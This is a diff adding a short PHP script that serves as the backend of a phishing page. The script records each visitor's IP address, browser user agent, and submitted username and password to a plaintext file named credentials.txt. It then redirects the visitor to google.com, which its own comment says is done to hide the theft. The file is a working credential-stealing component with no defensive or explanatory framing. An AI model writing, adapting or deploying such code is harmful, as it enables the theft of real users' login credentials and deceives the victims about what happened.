@@ -1,0 +1,14 @@
+<?php
+$target_ip = $_SERVER['REMOTE_ADDR'];
+$user_agent = $_SERVER['HTTP_USER_AGENT'];
+$username = $_POST['username'] ?? '';
+$password = $_POST['password'] ?? '';
+
+// Log data to a simple text file
+$log = "IP: $target_ip | UA: $user_agent | User: $username | Pass: $password\n";
+file_put_contents('credentials.txt', $log, FILE_APPEND);
+
+// Redirect to a fake success page or the real site to hide the theft
+header("Location: https://www.google.com");
+exit();
+?>
